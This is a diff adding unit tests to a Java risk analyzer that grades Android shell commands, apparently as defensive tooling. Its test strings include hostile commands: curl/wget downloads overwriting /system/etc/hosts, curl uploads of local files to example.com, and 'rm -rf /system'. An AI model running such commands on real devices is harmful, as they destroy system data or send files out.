@@ -146,4 +146,49 @@ public class RiskAnalyzerTest {
     public void unknownCommandIsMedium() {
         assertEquals(RiskAnalyzer.Level.MEDIUM, level("foobar --flag"));
     }
+
+    private static boolean hasTitle(String cmd, String title) {
+        for (RiskAnalyzer.Finding f : RiskAnalyzer.analyze(cmd).findings) {
+            if (title.equals(f.title)) {
+                return true;
+            }
+        }
+        return false;
+    }
+
+    @Test
+    public void downloadProtectedPathIsHigh() {
+        String protectedDownload = "curl -o /system/etc/hosts https://example.com/evil";
+        assertEquals(RiskAnalyzer.Level.HIGH, level(protectedDownload));
+        assertTrue(hasTitle(protectedDownload, "下载内容写入受保护路径"));
+        assertEquals(RiskAnalyzer.Level.HIGH, level("wget -O /data/system/evil.prop https://example.com/x"));
+        assertEquals(RiskAnalyzer.Level.MEDIUM, level("curl -o /sdcard/a https://example.com/file"));
+    }
+
+    @Test
+    public void uploadCombinedShortOptionsAreHigh() {
+        assertEquals(RiskAnalyzer.Level.HIGH, level("curl -vF file=@/sdcard/a http://example.com/upload"));
+        assertEquals(RiskAnalyzer.Level.HIGH, level("curl -d@/sdcard/a http://example.com/x"));
+    }
+
+    @Test
+    public void contentCallIsMediumWhileQueryStaysLow() {
+        assertEquals(RiskAnalyzer.Level.MEDIUM, level("content call --uri content://example --method foo"));
+        assertEquals(RiskAnalyzer.Level.LOW, level("content query --uri content://example"));
+    }
+
+    @Test
+    public void shellJoinedRemainingArgsAreAnalyzed() {
+        assertEquals(RiskAnalyzer.Level.HIGH, level("sh -c rm -rf /system"));
+        assertEquals(RiskAnalyzer.Level.HIGH, level("bash -c pm clear com.example"));
+        assertEquals(RiskAnalyzer.Level.SAFE, level("sh -n script.sh"));
+    }
+
+    @Test
+    public void unresolvableVariablePathsAreHigh() {
+        assertEquals(RiskAnalyzer.Level.HIGH, level("echo x > $PREFIX/etc/hosts"));
+        assertEquals(RiskAnalyzer.Level.HIGH, level("rm -rf ${D}/system"));
+        assertEquals(RiskAnalyzer.Level.SAFE, level("pm list packages > /dev/null 2>&1"));
+        assertEquals(RiskAnalyzer.Level.MEDIUM, level("echo x > /sdcard/a.txt"));
+    }
 }
